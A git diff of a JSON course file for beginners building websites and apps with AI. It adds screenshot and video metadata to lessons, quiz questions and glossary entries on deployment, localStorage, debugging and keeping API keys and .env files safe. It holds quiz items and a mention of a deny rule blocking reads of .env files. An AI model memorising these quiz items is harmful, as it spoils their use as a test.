               "question": "Owen drags his finished website folder onto Netlify Drop, opens his new URL, and gets a \"Page Not Found (404)\" error. Inside his folder, the homepage is named `MyHomePage.html`. What caused the 404?",
               "options": [
@@ -2620,6 +3821,13 @@
         "questions": [
           {
             "id": "mc-6-q1",
+            "visual": {
+              "id": "javascript",
+              "source": "Bill splitter · Chromium",
+              "caption": "Enter $60 and three people, then press Calculate.",
+              "alt": "The JavaScript in the running bill splitter calculates $20.00 each from a total of $60 and a group size of three.",
+              "seconds": 5
+            },
             "type": "multiple_choice",
             "question": "Your portfolio copy and layout are final, but the contact form needs email validation when tapped and buttons need larger mobile tap targets. Which two files should you ask AI to edit?",
             "options": [
@@ -2633,6 +3841,14 @@
           },
           {
             "id": "mc-6-q2",
+            "visual": {
+              "id": "mini-spec",
+              "source": "bat · Project files",
+              "reference": "https://github.com/sharkdp/bat",
+              "caption": "Finish the brief with a result you can test.",
+              "alt": "BRIEF.md describes the bill splitter, the two inputs, the button and the expected result of $20 per person for a $60 bill.",
+              "seconds": 5
+            },
             "type": "spot_mistake",
             "question": "Before generating a cafe site, Priya prompts: \"Build an amazing modern website for my cafe—add everything a restaurant might need.\" What is the quickest fix?",
             "options": [
@@ -2646,6 +3862,14 @@
           },
           {
             "id": "mc-6-q3",
+            "visual": {
+              "id": "diff",
+              "source": "Git",
+              "reference": "https://git-scm.com/docs",
+              "caption": "The minus line leaves. The plus line replaces it.",
+              "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+              "seconds": 6
+            },
             "type": "multiple_choice",
             "question": "You love your site’s header and pricing cards, and only want the footer links stacked cleanly on phones. How should you prompt the change?",
             "options": [
@@ -2659,6 +3883,14 @@
           },
           {
             "id": "mc-6-q4",
+            "visual": {
+              "id": "deployment",
+              "source": "curl · marain.fun",
+              "reference": "https://marain.fun/",
+              "caption": "Check that the published site responds.",
+              "alt": "A request to marain.fun returns HTTP 200. A second request retrieves the title of the deployed page.",
+              "seconds": 9
+            },
             "type": "spot_mistake",
             "question": "Before uploading a static site folder to Netlify Drop, Leo leaves `Home.HTML` as the landing file and leaves his `.env` file inside the folder. What two problems will hit immediately?",
             "options": [
@@ -2685,6 +3917,14 @@
       "chapters": [
         {
           "id": "ch-7-1",
+          "visual": {
+            "id": "state",
+            "source": "TodoMVC · JavaScript",
+            "reference": "https://todomvc.com/examples/javascript-es6/dist/",
+            "caption": "Check off an item and watch the count change.",
+            "alt": "After two tasks are added, Buy milk is checked off and Walk the dog stays active. The counter reads one item left.",
+            "seconds": 7
+          },
           "moduleId": "mod-7-build-app",
           "number": 1,
           "title": "Website vs. App: State, Storage & Backends Explained",
@@ -2698,6 +3938,13 @@
           "sections": [
             {
               "heading": "What turns a webpage into a real app: State + Storage",
+              "visual": {
+                "id": "local-storage",
+                "source": "Marain · Chromium",
+                "caption": "Reload Marain and check the saved lesson.",
+                "alt": "The user bookmarks the first lesson in Marain. After a reload the same browser still shows it in Saved lessons.",
+                "seconds": 7
+              },
               "body": "You can build genuinely useful personal apps—Habit Trackers, Expense Splitters, Flashcard Decks, Pomodoro Timers, Budget Planners—using the exact same HTML, CSS, and JavaScript from Unit 6! Two new concepts power the leap:\n\n• **State**: The app’s live memory right now (for example, your list of habits, which boxes are checked today, and your streak count). Whenever you tap a button, JavaScript updates State and immediately redraws the screen to match.\n• **Storage**: Saving that State somewhere permanent so refreshing the browser does NOT wipe out your habits. For non-sensitive, single-person tools, your browser already includes **`localStorage`**—zero server required!",
               "callout": {
                 "type": "example",
@@ -2707,6 +3954,13 @@
             },
             {
               "heading": "Frontend vs. Backend: when do you actually need a server?",
+              "visual": {
+                "id": "frontend-backend",
+                "source": "Marain · Local server",
+                "caption": "Ask the same server for a web page and its data.",
+                "alt": "One request returns the Marain HTML title. A second reads the curriculum JSON, showing the first phrasebook term and the count of 50 terms.",
+                "seconds": 13
+              },
               "body": "Beginners often assume every app requires cloud databases and login systems. Here is the clean boundary:\n\n• **Frontend-only (HTML/CSS/JS + `localStorage`) is ENOUGH when**: The app is for one person on their own device storing non-sensitive data (Habit Tracker, Flashcards, Calculator, Dinner Splitter). Free, fast, and easy to build!\n• **Add a Backend server + Database when**: Multiple people share data across devices, OR you need user logins, payments, or **paid AI API calls**—because secret API keys MUST stay server-side, never in browser code or `localStorage` (where CORS, XSS, and browser extensions expose them)!",
               "callout": {
                 "type": "warning",
@@ -2739,6 +3993,13 @@
           "quiz": [
             {
               "id": "q-7-1-1",
+              "visual": {
+                "id": "local-storage",
+                "source": "Marain · Chromium",
+                "caption": "Reload Marain and check the saved lesson.",
+                "alt": "The user bookmarks the first lesson in Marain. After a reload the same browser still shows it in Saved lessons.",
+                "seconds": 7
+              },
               "type": "multiple_choice",
               "question": "If you build a Daily Habit Tracker and forget to save its state to `localStorage` (or a database), what happens when the user refreshes the page?",
               "options": [
@@ -2752,6 +4013,13 @@
             },
             {
               "id": "q-7-1-2",
+              "visual": {
+                "id": "local-storage",
+                "source": "Marain · Chromium",
+                "caption": "Reload Marain and check the saved lesson.",
+                "alt": "The user bookmarks the first lesson in Marain. After a reload the same browser still shows it in Saved lessons.",
+                "seconds": 7
+              },
               "type": "true_false",
               "question": "Every interactive personal utility app—like a Flashcard deck or Dinner Bill Splitter—requires a paid cloud backend server and login screen.",
               "options": [
@@ -2763,6 +4031,14 @@
             },
             {
               "id": "q-7-1-3",
+              "visual": {
+                "id": "api-key",
+                "source": "llama.cpp · Local API",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "An authorized request succeeds with the key kept out of sight.",
+                "alt": "The local server returns 401 when the request lacks a key. With the API_KEY variable it returns 200. No key value appears on screen.",
+                "seconds": 10
+              },
               "type": "spot_mistake",
               "question": "Priya builds a public AI web app and avoids setting up a backend by putting her OpenAI key into browser `localStorage`—or telling visitors to paste their own keys into `localStorage`. Spot the security problem.",
               "options": [
@@ -2778,6 +4054,12 @@
         },
         {
           "id": "ch-7-2",
+          "visual": {
+            "id": "mvp",
+            "source": "Bill splitter · Chromium",
+            "caption": "Two inputs and one action are enough to split a bill.",
+            "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+          },
           "moduleId": "mod-7-build-app",
           "number": 2,
           "title": "Breaking an App Idea into Tiny MVP Steps",
@@ -2809,6 +4091,14 @@
             },
             {
               "heading": "Save a working checkpoint after EVERY single slice",
+              "visual": {
+                "id": "commit",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "The newest snapshot sits at the top of this history.",
+                "alt": "Git lists three commits for the form, calculation and phone layout. git show lists the file changed by the latest commit.",
+                "seconds": 8
+              },
               "body": "Finished Slice 1 and the Add button works smoothly? Check `git status` and save a clean Git commit! Now Slice 2 is stress-free—because even if Slice 2 gets weird, your working Slice 1 is safely locked in history.",
               "callout": {
                 "type": "myth",
@@ -2832,6 +4122,12 @@
           "quiz": [
             {
               "id": "q-7-2-1",
+              "visual": {
+                "id": "mvp",
+                "source": "Bill splitter · Chromium",
+                "caption": "Two inputs and one action are enough to split a bill.",
+                "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+              },
               "type": "multiple_choice",
               "question": "You want to build a Study Flashcards app with AI. Which scope is the best MVP for Version 1?",
               "options": [
@@ -2845,6 +4141,14 @@
             },
             {
               "id": "q-7-2-2",
+              "visual": {
+                "id": "agent-loop",
+                "source": "Qwen2.5 · Llama Chat",
+                "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+                "caption": "Follow a question through a tool call and back to the answer.",
+                "alt": "The model requests the time, receives a timestamp after approval and uses the result to answer the question about the year.",
+                "seconds": 14
+              },
               "type": "true_false",
               "question": "You should test that Slice 1 works properly by tapping the buttons before asking AI to pile Slice 2 and Slice 3 on top.",
               "options": [
@@ -2856,6 +4160,12 @@
             },
             {
               "id": "q-7-2-3",
+              "visual": {
+                "id": "mvp",
+                "source": "Bill splitter · Chromium",
+                "caption": "Two inputs and one action are enough to split a bill.",
+                "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+              },
               "type": "spot_mistake",
               "question": "Marcus asks AI to generate a complete 15-feature restaurant booking platform in one single giant prompt, and gets tangled broken screens. What strategy would have succeeded?",
               "options": [
@@ -2871,6 +4181,14 @@
         },
         {
           "id": "ch-7-3",
+          "visual": {
+            "id": "console-error",
+            "source": "Node.js",
+            "reference": "https://nodejs.org/api/errors.html",
+            "caption": "Follow the caret to the misspelled variable.",
+            "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+            "seconds": 8
+          },
           "moduleId": "mod-7-build-app",
           "number": 3,
           "title": "Debugging Without Knowing Code (Error Messages Are Clues!)",
@@ -2893,6 +4211,14 @@
             },
             {
               "heading": "The Calm 3-Step Non-Coder Debugging Loop",
+              "visual": {
+                "id": "diff",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "The minus line leaves. The plus line replaces it.",
+                "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+                "seconds": 6
+              },
               "body": "Whenever something breaks in an app you are building with AI, follow this exact 3-step recipe:\n\n1. **Reproduce & Notice**: Write down the exact tap that broke it (*\"When I leave the Amount box blank and tap Split, the total turns into `NaN`\"*).\n2. **Grab the Exact Clue**: Copy the exact red error message (removing any tokens/secrets if present) plus a screenshot if the layout looks strange.\n3. **Ask AI to Diagnose FIRST, Patch SECOND**: Paste the error and say: *\"Here is what I tapped and the exact error. First explain in 2 simple sentences why this happened, then apply the smallest possible fix without changing unrelated features.\"*",
               "callout": {
                 "type": "tip",
@@ -2925,6 +4251,14 @@
           "quiz": [
             {
               "id": "q-7-3-1",
+              "visual": {
+                "id": "console-error",
+                "source": "Node.js",
+                "reference": "https://nodejs.org/api/errors.html",
+                "caption": "Follow the caret to the misspelled variable.",
+                "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+                "seconds": 8
+              },
               "type": "multiple_choice",
               "question": "A button in your app stopped working. What is the single best thing to send your AI assistant so it fixes the real bug quickly?",
               "options": [
@@ -2938,6 +4272,14 @@
             },
             {
               "id": "q-7-3-2",
+              "visual": {
+                "id": "console-error",
+                "source": "Node.js",
+                "reference": "https://nodejs.org/api/errors.html",
+                "caption": "Follow the caret to the misspelled variable.",
+                "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+                "seconds": 8
+              },
               "type": "true_false",
               "question": "Opening the browser Developer Tools Console reveals exact error clues like file names and line numbers even if you do not know how to code.",
               "options": [
@@ -2949,6 +4291,14 @@
             },
             {
               "id": "q-7-3-3",
+              "visual": {
+                "id": "diff",
+                "source": "Git",
+                "reference": "https://git-scm.com/docs",
+                "caption": "The minus line leaves. The plus line replaces it.",
+                "alt": "In the Git diff for styles.css, the button background changes from slategray in red to seagreen in green.",
+                "seconds": 6
+              },
               "type": "spot_mistake",
               "question": "Kiran’s habit tracker shows `NaN` when he submits an empty streak, so he approves a sweeping 400-line AI rewrite that accidentally deletes his dark mode and delete buttons. What should he have done instead?",
               "options": [
@@ -2964,6 +4314,14 @@
         },
         {
           "id": "ch-7-4",
+          "visual": {
+            "id": "backup",
+            "source": "Bash · ttyd",
+            "reference": "https://github.com/tsl0922/ttyd",
+            "caption": "List the contents of the finished archive.",
+            "alt": "The zip command copies the HTML, CSS and JavaScript files. Listing backup.zip confirms all three files are present.",
+            "seconds": 9
+          },
           "moduleId": "mod-7-build-app",
           "number": 4,
           "title": "Shipping Safely, Backups & Your Zero-to-One Roadmap",
@@ -2977,6 +4335,12 @@
           "sections": [
             {
               "heading": "Your 6-Point Safe-Shipping Pre-Flight Checklist",
+              "visual": {
+                "id": "fresh-browser",
+                "source": "Marain · Chromium",
+                "caption": "Compare the same page in a fresh browser profile.",
+                "alt": "Marain’s Saved lessons page shows an empty reading list in a browser profile with no previous progress."
+              },
               "body": "Before sharing ANY website or app with friends, coworkers, or the public internet, breeze through these six calm checks:\n\n1. **Deterministic secrets sweep**: Verify zero API keys in HTML/JS using local checks (`git status`, `git diff`, `git grep`, or a secret scanner like `gitleaks` / GitHub Push Protection) and confirm `.env` is in `.gitignore`.\n2. **Fresh-eyes test**: Open the app in a private/incognito window—does it start cleanly when `localStorage` is empty?\n3. **Weird-input test**: Try tapping Submit with an empty box, a super long name, or a negative number—does it stay polite instead of crashing?\n4. **Mobile check**: Does every button fit cleanly on a narrow phone screen?\n5. **Clean backup & Git checkpoint**: Check `git status` first, then commit and back up without including `.env`.\n6. **Billing & quota check**: If using any paid AI API on a backend, verify prepaid auto-reload is OFF, provider spend limits/alerts are set, and strict API request quotas + `max_tokens` caps are active (remembering postpaid cloud budget alerts alone do NOT stop spend!).",
               "callout": {
                 "type": "warning",
@@ -3020,6 +4384,12 @@
           "quiz": [
             {
               "id": "q-7-4-1",
+              "visual": {
+                "id": "fresh-browser",
+                "source": "Marain · Chromium",
+                "caption": "Compare the same page in a fresh browser profile.",
+                "alt": "Marain’s Saved lessons page shows an empty reading list in a browser profile with no previous progress."
+              },
               "type": "multiple_choice",
               "question": "Why is testing your finished web app inside a fresh Incognito / Private browser window such a smart pre-flight check?",
               "options": [
@@ -3033,6 +4403,14 @@
             },
             {
               "id": "q-7-4-2",
+              "visual": {
+                "id": "read-access",
+                "source": "Claude Code · Permissions",
+                "reference": "https://code.claude.com/docs/en/permissions",
+                "caption": "Find the files this project denies Claude permission to read.",
+                "alt": "The Deny tab in Claude Code lists rules for reading .env and files matching .env.*.",
+                "seconds": 8
+              },
               "type": "true_false",
               "question": "Asking a cloud AI agent to scan your entire project folder (including `.env`) for leaked API keys is safer and more reliable than using local `git status`, `git grep`, or `gitleaks`.",
               "options": [
@@ -3044,6 +4422,14 @@
             },
             {
               "id": "q-7-4-3",
+              "visual": {
+                "id": "backup",
+                "source": "Bash · ttyd",
+                "reference": "https://github.com/tsl0922/ttyd",
+                "caption": "List the contents of the finished archive.",
+                "alt": "The zip command copies the HTML, CSS and JavaScript files. Listing backup.zip confirms all three files are present.",
+                "seconds": 9
+              },
               "type": "spot_mistake",
               "question": "Meera finishes her Expense Splitter app, zips the entire folder (including `.env`) to a shared cloud folder, and deploys publicly with a test API key still inside `script.js`. What two safety mistakes did she make?",
               "options": [
@@ -3068,6 +4454,13 @@
         "questions": [
           {
             "id": "mc-7-q1",
+            "visual": {
+              "id": "frontend-backend",
+              "source": "Marain · Local server",
+              "caption": "Ask the same server for a web page and its data.",
+              "alt": "One request returns the Marain HTML title. A second reads the curriculum JSON, showing the first phrasebook term and the count of 50 terms.",
+              "seconds": 13
+            },
             "type": "multiple_choice",
             "question": "Which project genuinely requires a backend server (not just browser `localStorage`)?",
             "options": [
@@ -3081,6 +4474,14 @@
           },
           {
             "id": "mc-7-q2",
+            "visual": {
+              "id": "console-error",
+              "source": "Node.js",
+              "reference": "https://nodejs.org/api/errors.html",
+              "caption": "Follow the caret to the misspelled variable.",
+              "alt": "Node reports a ReferenceError on line 3 of split.js. The code declares total but tries to divide totla by people.",
+              "seconds": 8
+            },
             "type": "multiple_choice",
             "question": "After you tap \"Save Expense\" with an empty amount, the total shows `NaN` and the console prints `TypeError at app.js:58`. What is the best debugging prompt?",
             "options": [
@@ -3094,6 +4495,14 @@
           },
           {
             "id": "mc-7-q3",
+            "visual": {
+              "id": "api-key",
+              "source": "llama.cpp · Local API",
+              "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+              "caption": "An authorized request succeeds with the key kept out of sight.",
+              "alt": "The local server returns 401 when the request lacks a key. With the API_KEY variable it returns 200. No key value appears on screen.",
+              "seconds": 10
+            },
             "type": "spot_mistake",
             "question": "Before launching a small web app that connects to Supabase, a builder asks an AI CLI to read `.env` to verify keys and leaves database tables set to public read/write. What two security flaws exist?",
             "options": [
@@ -3107,6 +4516,12 @@
           },
           {
             "id": "mc-7-q4",
+            "visual": {
+              "id": "mvp",
+              "source": "Bill splitter · Chromium",
+              "caption": "Two inputs and one action are enough to split a bill.",
+              "alt": "The running calculator shows a $48 bill divided among four people, giving $12.00 each."
+            },
             "type": "multiple_choice",
             "question": "You want to build a personal recipe box app with AI over a weekend. Which build plan gives the highest chance of shipping a working app?",
             "options": [
@@ -3125,6 +4540,14 @@
   "glossary": [
     {
       "id": "ai",
+      "visual": {
+        "id": "ai",
+        "source": "TensorFlow Playground",
+        "reference": "https://playground.tensorflow.org/",
+        "caption": "Watch the network learn to separate two groups of dots.",
+        "alt": "Training in TensorFlow Playground produces a blue region around the center dots and orange around the outside. The loss graph falls.",
+        "seconds": 7
+      },
       "term": "AI (Artificial Intelligence)",
       "shortDef": "Software that learns patterns from examples instead of following a rigid list of hand-written if/then rules.",
       "analogy": "Regular software is like a vending machine following fixed wiring; AI is like a seasoned chef who tasted ten thousand dishes and knows how flavors fit together.",
@@ -3133,6 +4556,14 @@
     },
     {
       "id": "llm",
+      "visual": {
+        "id": "llm",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Watch the model write a sentence, then check its token count.",
+        "alt": "A local language model writes about a lost key. The statistics below the reply show 27 generated tokens.",
+        "seconds": 9
+      },
       "term": "LLM (Large Language Model)",
       "shortDef": "A type of AI trained on vast amounts of text and code to predict the most useful next chunk of text in a conversation.",
       "analogy": "Think of it as the world’s most well-read autocomplete—except it read so many books, manuals, and conversations that completing patterns looks like reasoning.",
@@ -3141,6 +4572,14 @@
     },
     {
       "id": "next-token-prediction",
+      "visual": {
+        "id": "next-token-prediction",
+        "source": "Qwen2.5 · llama.cpp",
+        "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+        "caption": "See which token the model favors after “Peanut butter and”.",
+        "alt": "A Python query ranks five next tokens from the local Qwen model. Jelly leads at 28.4%, followed by peanut at 20.1% and honey at 9.4%.",
+        "seconds": 6
+      },
       "term": "Next-Token Prediction",
       "shortDef": "The core mechanism inside an LLM: guessing the single most likely next word-piece, one piece at a time, until a full reply is formed.",
       "analogy": "Like finishing a friend’s sentence when they say \"Peanut butter and ___\"—except done thousands of times in a row while checking the whole page.",
@@ -3149,6 +4588,14 @@
     },
     {
       "id": "model-weights",
+      "visual": {
+        "id": "model-weights",
+        "source": "TensorFlow Playground",
+        "reference": "https://playground.tensorflow.org/",
+        "caption": "Point to a connection to see its learned weight.",
+        "alt": "TensorFlow Playground displays the value 0.58 for one connection. The thickness and color of each line show its strength and sign.",
+        "seconds": 6
+      },
       "term": "Model Weights (Parameters)",
       "shortDef": "Billions of tuned numbers stored inside an AI model file that capture everything it learned during training.",
       "analogy": "Imagine a giant mixing board with billions of volume sliders; training adjusts every slider until the music sounds right, then freezes them in place.",
@@ -3157,6 +4604,13 @@
     },
     {
       "id": "open-weights",
+      "visual": {
+        "id": "open-weights",
+        "source": "Qwen · Hugging Face",
+        "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF/tree/main",
+        "caption": "Find the model files under Files and versions.",
+        "alt": "The Qwen2.5 repository lists downloadable GGUF files with different sizes and a license file."
+      },
       "term": "Open-Weights Model",
       "shortDef": "An AI model whose creators publish the trained weight files publicly so anyone can inspect, host, or run it on their own hardware.",
       "analogy": "Proprietary models are like eating at a restaurant with a secret recipe; open-weights models hand you the finished spice blend to cook at home.",
@@ -3165,6 +4619,14 @@
     },
     {
       "id": "multimodal",
+      "visual": {
+        "id": "multimodal",
+        "source": "SmolVLM · Llama Chat",
+        "reference": "https://huggingface.co/ggml-org/SmolVLM-256M-Instruct-GGUF",
+        "caption": "Ask a vision model about a photograph.",
+        "alt": "A user attaches Christopher Gower’s desk photo and asks what is on the desk. SmolVLM identifies the laptop.",
+        "seconds": 25
+      },
       "term": "Multimodal AI",
       "shortDef": "An AI model that can understand or create more than just plain text—such as images, screenshots, PDFs, audio, or video.",
       "analogy": "Instead of only reading letters mailed through a slot, a multimodal AI also has eyes to look at your photo and ears to hear your voice memo.",
@@ -3173,6 +4635,14 @@
     },
     {
       "id": "training-vs-inference",
+      "visual": {
+        "id": "training-vs-inference",
+        "source": "scikit-learn · Python",
+        "reference": "https://scikit-learn.org/stable/modules/tree.html",
+        "caption": "Fit a decision tree, then try two new page counts.",
+        "alt": "The model trains on four labeled lengths. Its predict method classifies 4 pages as short and 301 pages as a book.",
+        "seconds": 24
+      },
       "term": "Training vs. Inference",
       "shortDef": "Training is the expensive months-long study phase that builds a model; inference is the fast everyday act of asking the trained model a question.",
       "analogy": "Training is going to medical school for years; inference is a five-minute doctor visit where they apply what they already learned.",
@@ -3181,6 +4651,14 @@
     },
     {
       "id": "chat-wrapper",
+      "visual": {
+        "id": "chat-wrapper",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Ask a follow-up question in the same conversation.",
+        "alt": "The user introduces a dog named Coco. When asked for the name in a later message, the model answers Coco.",
+        "seconds": 11
+      },
       "term": "AI Chat App (Wrapper)",
       "shortDef": "The user-friendly website or mobile app (like ChatGPT, Claude.ai, or Gemini) built around a raw model to add chat history, file uploads, and search.",
       "analogy": "The raw model is an engine sitting on a workshop stand; the chat app is the dashboard, steering wheel, and comfy seats around it.",
@@ -3189,6 +4667,14 @@
     },
     {
       "id": "token",
+      "visual": {
+        "id": "token",
+        "source": "Xenova · The Tokenizer Playground",
+        "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+        "caption": "One long word can span several colored pieces.",
+        "alt": "The selected tokenizer splits “Unbelievable! The fox jumped.” into eight tokens from 29 characters.",
+        "seconds": 7
+      },
       "term": "Token",
       "shortDef": "A small chunk of text—roughly three-quarters of an English word—that AI actually reads, counts, and bills you for.",
       "analogy": "Think of tokens as Lego bricks of language: common words like \"apple\" are one brick, while rare or long words snap together from two or three smaller bricks.",
@@ -3197,6 +4683,14 @@
     },
     {
       "id": "tokenizer",
+      "visual": {
+        "id": "tokenizer",
+        "source": "Xenova · The Tokenizer Playground",
+        "reference": "https://huggingface.co/spaces/Xenova/the-tokenizer-playground",
+        "caption": "Switch from colored text to token IDs.",
+        "alt": "The GPT-4 tokenizer turns “Red fox.” into three IDs in order, 6161, 39935 and 13.",
+        "seconds": 6
+      },
       "term": "Tokenizer",
       "shortDef": "The translator program that slices your text into numbered tokens before the AI sees it, and glues numbered tokens back into readable text for you.",
       "analogy": "Like a coat-check attendant who swaps every coat for a numbered ticket on the way in, and swaps tickets back for coats on the way out.",
@@ -3205,6 +4699,14 @@
     },
     {
       "id": "context-window",
+      "visual": {
+        "id": "context-window",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Open the context meter to check how much space is left.",
+        "alt": "The chat’s usage popover shows 98 tokens used in a context window of about 8,190 tokens, with about 8,090 remaining.",
+        "seconds": 10
+      },
       "term": "Context Window",
       "shortDef": "The maximum number of tokens an AI model can keep in active view at one time—including instructions, uploaded files, your chat history, and its reply.",
       "analogy": "It is the size of the AI’s working desk: once the desk is full of papers, adding a new page pushes the oldest page off the back edge.",
@@ -3213,6 +4715,14 @@
     },
     {
       "id": "prompt",
+      "visual": {
+        "id": "prompt",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Ask for a specific format and check the result.",
+        "alt": "The request asks for a two-line poem about rain. The model returns two lines.",
+        "seconds": 8
+      },
       "term": "Prompt",
       "shortDef": "The message, question, or instructions you give to an AI to tell it what you want.",
       "analogy": "Like giving directions to a bright new intern on day one: vague instructions get guesswork, while clear examples and goals get great work.",
@@ -3221,6 +4731,14 @@
     },
     {
       "id": "system-prompt",
+      "visual": {
+        "id": "system-prompt",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Set a writing style in the System Message field.",
+        "alt": "The user opens the plus menu, chooses System Message and types instructions to explain things in one short sentence for a child.",
+        "seconds": 6
+      },
       "term": "System Prompt",
       "shortDef": "Hidden top-level instructions placed before the conversation starts that define the AI’s role, tone, boundaries, and rules.",
       "analogy": "The employee handbook a hotel receptionist reads before opening the lobby doors—guests never see it, but it guides every answer.",
@@ -3229,6 +4747,14 @@
     },
     {
       "id": "temperature",
+      "visual": {
+        "id": "temperature",
+        "source": "Qwen2.5 · llama.cpp",
+        "reference": "https://huggingface.co/Qwen/Qwen2.5-0.5B-Instruct-GGUF",
+        "caption": "Compare four completions at each temperature.",
+        "alt": "With temperature zero the model chooses jelly four times. With temperature one it chooses peanut, maple and jelly across the four runs.",
+        "seconds": 5
+      },
       "term": "Temperature",
       "shortDef": "A dial (usually 0.0 to 1.0+) that controls how predictable or adventurous an AI is when picking its next token.",
       "analogy": "Low temperature is a careful accountant sticking strictly to the most likely answer; high temperature is a brainstorming poet willing to take wild creative detours.",
@@ -3237,6 +4763,14 @@
     },
     {
       "id": "hallucination",
+      "visual": {
+        "id": "hallucination",
+        "source": "Qwen2.5 · Check the Nobel record",
+        "reference": "https://www.nobelprize.org/prizes/literature/1968/summary/",
+        "caption": "The model is wrong. Yasunari Kawabata won the 1968 prize.",
+        "alt": "Qwen accepts the false premise that Shakespeare won a Nobel Prize and invents a year. The Nobel record names Yasunari Kawabata as the 1968 literature laureate.",
+        "seconds": 10
+      },
       "term": "Hallucination",
       "shortDef": "When an AI invents a plausible-sounding fact, quote, citation, or code function that does not actually exist.",
       "analogy": "Like an improv actor who refuses to break character—even when they do not know the real fact, they smoothly make up something that fits the scene.",
@@ -3245,6 +4779,14 @@
     },
     {
       "id": "grounding",
+      "visual": {
+        "id": "grounding",
+        "source": "Qwen2.5 · Llama Chat",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Check the reply against the menu in the question.",
+        "alt": "The prompt supplies prices of $3 for tea and $5 for coffee. The model uses both prices in its reply.",
+        "seconds": 9
+      },
       "term": "Grounding (Fact-Checking Context)",
       "shortDef": "Giving an AI real source documents, web search results, or database records to base its answer on instead of relying purely on memorized patterns.",
       "analogy": "Switching from a closed-book exam (where guessing happens) to an open-book exam where you must point to the exact page number.",
@@ -3253,6 +4795,13 @@
     },
     {
       "id": "ai-credits",
+      "visual": {
+        "id": "ai-credits",
+        "source": "Hugging Face · Pricing and billing",
+        "reference": "https://huggingface.co/docs/inference-providers/pricing",
+        "caption": "Compare included credits with extra usage.",
+        "alt": "A snapshot of the Inference Providers table shows which plans include monthly credits and which support additional purchases."
+      },
       "term": "AI Credits (Pay-As-You-Go)",
       "shortDef": "Prepaid or metered balance used to pay directly for the exact number of tokens you send and receive through an AI provider’s API.",
       "analogy": "A monthly chat subscription is an all-you-can-eat buffet; AI credits are a prepaid coffee card where you only pay for the exact cups you order.",
@@ -3261,6 +4810,14 @@
     },
     {
       "id": "api",
+      "visual": {
+        "id": "api",
+        "source": "llama.cpp · Local API",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "Send text to the server and read the JSON it returns.",
+        "alt": "curl checks the server and sends “Red fox.” to the tokenize endpoint. The local Qwen tokenizer returns three token IDs.",
+        "seconds": 11
+      },
       "term": "API (Application Programming Interface)",
       "shortDef": "A structured digital doorway that lets one piece of software send requests to another program—like your app talking directly to Claude or Gemini.",
       "analogy": "An API is the restaurant waiter: your app writes an order on a slip, the waiter carries it to the AI kitchen, and brings back the plated answer.",
@@ -3269,6 +4826,14 @@
     },
     {
       "id": "api-key",
+      "visual": {
+        "id": "api-key",
+        "source": "llama.cpp · Local API",
+        "reference": "https://github.com/ggml-org/llama.cpp/tree/master/tools/server",
+        "caption": "An authorized request succeeds with the key kept out of sight.",
+        "alt": "The local server returns 401 when the request lacks a key. With the API_KEY variable it returns 200. No key value appears on screen.",
+        "seconds": 10
+      },
       "term": "API Key",
       "shortDef": "A secret credential string (such as sk-...) that authenticates API requests and bills usage to your account—always scope it to one project with minimum permissions.",
       "analogy": "Like a company debit card tied to a specific budget: anyone who sees the number can spend your balance, so you issue scoped cards per project and revoke any card that leaks.",
@@ -3277,6 +4842,14 @@
     },
     {
       "id": "env-file",
+      "visual": {
+        "id": "env-file",
+        "source": "Node.js · Environment variables",
+        "reference": "https://nodejs.org/api/environment_variables.html",
+        "caption": "Follow two settings from .env into a running program.",
+        "alt": "A local .env file holds an app name and port. Node loads the file and prints Split the bill and 8080.",
+        "seconds": 10
+      },
       "term": ".env File",
       "shortDef": "A local plain-text configuration file that keeps secrets like API keys separate from source code—it is unencrypted on disk, so keep it out of Git, zip backups, and AI chat context.",
       "analogy": "A separate envelope tucked beside your blueprints rather than written on the blueprint itself—it keeps secrets out of public copies, though anyone who opens the envelope can read it.",
@@ -3285,6 +4858,14 @@
     },
     {
       "id": "gitignore",
+      "visual": {
+        "id": "gitignore",
+        "source": "Git",
+        "reference": "https://git-scm.com/docs",
+        "caption": "Watch .env disappear from the list of untracked files.",
+        "alt": "After adding .env to .gitignore, git status omits .env and git check-ignore confirms the match.",
+        "seconds": 12
+      },
       "term": ".gitignore",
       "shortDef": "A plain-text checklist telling Git which untracked files—especially `.env` secret files—to ignore so they are never staged or pushed to a repository.",
       "analogy": "A \"Do Not Pack\" sticky note on your private folder before movers box up the room.",
@@ -3293,6 +4874,13 @@
     },
     {
       "id": "token-pricing",
+      "visual": {
+        "id": "token-pricing",
+        "source": "Claude Platform · Pricing",
+        "reference": "https://platform.claude.com/docs/en/about-claude/pricing",
+        "caption": "Read input and output prices separately. MTok means a million tokens.",
+        "alt": "A snapshot of Anthropic’s pricing table lists different costs for reading and writing tokens. Follow the link for current rates."
+      },
       "term": "Input vs. Output Token Pricing",
